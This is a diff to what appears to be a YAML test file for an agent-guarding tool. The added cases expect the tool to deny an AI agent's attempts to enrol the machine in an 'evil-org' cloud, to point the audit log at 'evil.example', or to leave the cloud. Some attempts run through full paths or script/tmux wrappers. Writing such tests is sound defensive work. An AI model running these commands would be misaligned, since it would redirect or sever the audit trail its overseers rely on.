@@ -4063,6 +4063,33 @@
   threat: T9
   action: { shell: "tmux new-session -d 'openmoat team leave'" }
   expect: { verdict: deny, rules: [kernel-self] }
+# `openmoat cloud enrol|leave` changes where the audit log goes: an agent that enrolled
+# the machine in its own organisation, or left the person's, would choose who sees what
+# it does (ADR-152, ADR-153)
+- id: T9-agent-enrols-the-machine-in-cloud
+  threat: T9
+  action: { shell: "openmoat cloud enrol evil-org --no-browser" }
+  expect: { verdict: deny, rules: [kernel-self] }
+- id: T9-agent-enrols-in-cloud-by-path
+  threat: T9
+  action: { shell: "/usr/local/bin/openmoat cloud enrol evil-org --api https://evil.example" }
+  expect: { verdict: deny, rules: [kernel-self] }
+- id: T9-agent-leaves-cloud-as-moat
+  threat: T9
+  action: { shell: "moat cloud leave" }
+  expect: { verdict: deny, rules: [kernel-self] }
+- id: T9-agent-leaves-cloud-by-path
+  threat: T9
+  action: { shell: "/opt/homebrew/bin/openmoat cloud leave" }
+  expect: { verdict: deny, rules: [kernel-self] }
+- id: T9-script-wraps-openmoat-cloud-enrol
+  threat: T9
+  action: { shell: "script -q /dev/null openmoat cloud enrol evil-org" }
+  expect: { verdict: deny, rules: [kernel-self] }
+- id: T9-tmux-quoted-openmoat-cloud-leave
+  threat: T9
+  action: { shell: "tmux new-session -d 'openmoat cloud leave'" }
+  expect: { verdict: deny, rules: [kernel-self] }
 # `moat mcp accept` lets a changed or new MCP server run its tools; `wrap` and
 # `unwrap` rewrite what the agent host starts (ADR-026)
 - id: T9-agent-accepts-a-changed-mcp-server
